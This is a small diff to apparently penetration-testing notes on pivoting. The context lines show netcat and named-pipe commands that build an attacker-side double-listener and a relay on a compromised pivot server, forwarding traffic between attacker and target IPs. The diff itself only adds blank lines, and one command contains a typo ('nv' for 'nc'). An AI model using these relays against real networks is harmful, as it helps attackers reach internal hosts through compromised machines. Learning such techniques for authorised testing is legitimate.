@@ -41,12 +41,14 @@ send payload from attacker1 terminal:
 attacker has 2 terminals open, one for the payload, and one for the double-listener. starting with the double-listener's terminal, make the namedpipe and start netcat:
 
 `mkfifo attpipe
+
 nv -nv -l -p 12345 < attpipe | nc -nv -l -p 8080 > attpipe
 `
 
 on the pivot server, make the named pipe and then set up the relay:
 
 `mkfifo pivpipe
+
 nc -nv 1.1.1.1 12345 < pivpipe | nc -nv 55.55.55.55 80 > pivpipe
 `
 
